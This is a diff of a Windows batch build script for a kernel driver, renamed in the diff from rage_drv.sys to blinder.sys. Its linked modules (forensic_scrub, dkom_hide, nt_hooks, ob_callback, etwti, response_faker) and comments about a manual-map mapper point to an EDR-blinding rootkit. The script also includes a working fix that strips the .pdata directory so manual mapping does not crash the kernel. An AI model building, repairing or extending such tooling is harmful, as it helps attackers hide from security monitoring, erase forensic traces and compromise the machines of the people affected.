@@ -1,5 +1,5 @@
 @echo off
-rem Build rage_drv.sys (integrated blinder) from Windows Driver Kit 10 + VS 2022.
+rem Build blinder.sys (integrated blinder) from Windows Driver Kit 10 + VS 2022.
 rem Run from "x64 Native Tools Command Prompt for VS 2022" (or run _do_build.bat
 rem which auto-invokes vcvarsall first).
 
@@ -53,32 +53,32 @@ for %%f in (main.c forensic_scrub.c dkom_hide.c nt_hooks.c ob_callback.c etwti.c
 set LDFLAGS=/nologo /DRIVER /ENTRY:DriverEntry /SUBSYSTEM:NATIVE,10.0 /NODEFAULTLIB /INCREMENTAL:NO
 set LDFLAGS=!LDFLAGS! /RELEASE /OPT:REF,ICF /MACHINE:X64 /STACK:0x40000,0x1000 /ALIGN:0x1000
 
-echo [link] rage_drv.sys
-link !LDFLAGS! main.obj forensic_scrub.obj dkom_hide.obj nt_hooks.obj ob_callback.obj etwti.obj vad_filter.obj response_faker.obj utils.obj !LIBS! /OUT:rage_drv.sys
+echo [link] blinder.sys
+link !LDFLAGS! main.obj forensic_scrub.obj dkom_hide.obj nt_hooks.obj ob_callback.obj etwti.obj vad_filter.obj response_faker.obj utils.obj !LIBS! /OUT:blinder.sys
 if errorlevel 1 (
     echo LINK FAILED
     exit /b 1
 )
 
 del /q *.obj 2>nul
-del /q rage_drv.exp 2>nul
-del /q rage_drv.lib 2>nul
+del /q blinder.exp 2>nul
+del /q blinder.lib 2>nul
 
 rem --- CRITICAL: strip .pdata data directory ------------------------------
-rem BSOD 0xE4 root cause: RAGE mapper calls nt!RtlInsertInvertedFunctionTable
+rem BSOD 0xE4 root cause: manual-map mapper calls nt!RtlInsertInvertedFunctionTable
 rem on any payload with .pdata, inserting an entry that corrupts kernel
 rem exception-unwind path → doubled worker item → bugcheck. Fix: zero
 rem OptionalHeader.DataDirectory[3] so the mapper's directory read
 rem returns 0 and it skips the RIFT call.
-echo [strip_pdata] patching rage_drv.sys
+echo [strip_pdata] patching blinder.sys
 where python >nul 2>&1 && (
-    python strip_pdata.py rage_drv.sys
+    python strip_pdata.py blinder.sys
 ) || (
-    where py >nul 2>&1 && py strip_pdata.py rage_drv.sys || (
-        echo WARNING: python not found — rage_drv.sys WILL CRASH if mapper calls RIFT
+    where py >nul 2>&1 && py strip_pdata.py blinder.sys || (
+        echo WARNING: python not found — blinder.sys WILL CRASH if mapper calls RIFT
     )
 )
 
 echo.
-echo Built rage_drv.sys
-dir /b rage_drv.sys
+echo Built blinder.sys
+dir /b blinder.sys
